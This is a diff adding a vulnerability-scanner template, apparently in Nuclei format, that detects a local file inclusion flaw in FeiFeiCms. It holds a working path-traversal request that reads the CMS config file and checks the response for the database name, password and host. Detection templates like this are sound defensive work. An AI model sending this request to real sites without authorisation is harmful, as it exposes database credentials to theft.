@@ -1,0 +1,35 @@
+id: feifeicms-lfr
+name: FeiFeiCms - Local File Inclusion
+author: princechaddha
+severity: high
+description: FeiFeiCms is vulnerable to local file inclusion.
+tags:
+- feifeicms
+- lfi
+- vuln
+- nuclei
+references:
+- https://www.cnblogs.com/jinqi520/p/10202615.html
+- https://gitee.com/daicuo/feifeicms
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /index.php?s=Admin-Data-down&id=../../Conf/config.php
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    condition: and
+    words:
+    - <?php
+    - db_name
+    - db_pwd
+    - db_host
